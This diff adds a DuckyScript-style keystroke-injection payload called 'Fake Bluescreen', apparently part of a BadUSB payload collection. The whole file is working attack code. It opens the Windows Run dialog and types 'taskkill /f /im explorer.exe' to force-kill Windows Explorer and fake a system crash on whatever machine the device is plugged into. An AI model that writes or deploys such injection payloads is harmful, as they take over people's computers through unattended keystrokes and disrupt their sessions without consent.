@@ -1,0 +1,15 @@
+REM ================================================
+REM Payload: Fake Bluescreen
+REM ================================================
+REM Kills Windows Explorer to simulate a BSOD.
+REM Uses: lib/open_run.dd
+REM ================================================
+
+REM --- Open Run Dialog (lib/open_run.dd) ---
+DELAY 500
+GUI r
+DELAY 500
+
+REM --- Kill Explorer ---
+STRING taskkill /f /im explorer.exe
+ENTER
